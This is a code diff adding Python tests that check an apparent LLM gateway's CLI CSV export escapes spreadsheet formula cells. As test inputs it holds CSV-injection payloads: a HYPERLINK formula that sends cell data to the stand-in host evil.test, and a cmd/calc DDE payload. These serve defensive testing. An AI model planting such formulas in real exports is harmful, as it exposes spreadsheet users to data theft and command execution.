@@ -324,3 +324,38 @@ async def test_gpu_breakeven(client, gateway, monkeypatch):
 
     monkeypatch.setattr(gpu_sizing, "refresh", works)
     assert (await client.post("/v1/reports/gpu/breakeven/refresh", headers=auth(LEAD_KEY))).json() == {"offers": 317}
+
+def test_the_clis_csv_export_escapes_formula_cells(tmp_path):
+    """`meritorder export --format csv` wrote the ledger's text as it was: a cell starting with = + - or @ is a formula to
+    a spreadsheet. It goes through the same guard as requests.csv now."""
+    from meritorder.export import LedgerWriter, csv_cell
+
+    row = ledger_row(requested_model='=HYPERLINK("http://evil.test/?"&A1,"click")', error="+cmd|' /C calc'!A0", route_reason="@SUM(1+1)",
+                     session_id="-2+3", user_id="alice", actual_cost=-1.5, tags={"=a": "+b"})
+    w = LedgerWriter("csv", tmp_path / "out.csv")
+    w.write(json.dumps(row, default=str))
+    w.close()
+    got = next(csv.DictReader(io.StringIO((tmp_path / "out.csv").read_text())))
+    for col in ("requested_model", "error", "route_reason", "session_id"):
+        assert got[col] == "'" + row[col] == csv_cell(row[col]), col
+    assert got["user_id"] == "alice" and float(got["actual_cost"]) == -1.5  # other text and numbers as they are
+    assert json.loads(got["tags"]) == {"=a": "+b"}  # a JSON object starts with a brace: never a formula
+
+
+async def test_a_session_id_reads_the_same_in_the_clis_csv_as_in_requests_csv(client, gateway, tmp_path):
+    """A client chooses its session id (letters, digits and + - @ among others): from the request to the ledger to
+    export.jsonl to the CLI's CSV."""
+    from meritorder.export import LedgerWriter
+
+    r = await client.post("/v1/chat/completions", headers={**auth(), "x-session-id": "+A1+A2"},
+                          json={"model": "small", "messages": [{"role": "user", "content": "hi"}]})
+    assert r.status_code == 200
+    await gateway.drain()
+    out = await client.get("/v1/reports/export.jsonl", headers=auth(ADMIN_KEY))
+    w = LedgerWriter("csv", tmp_path / "out.csv")
+    for line in out.text.splitlines():
+        w.write(line)
+    w.close()
+    cli = next(csv.DictReader(io.StringIO((tmp_path / "out.csv").read_text())))
+    web = next(csv.DictReader(io.StringIO((await client.get("/v1/reports/requests.csv", headers=auth(ADMIN_KEY))).text)))
+    assert cli["session_id"] == web["session_id"] == "'+A1+A2"
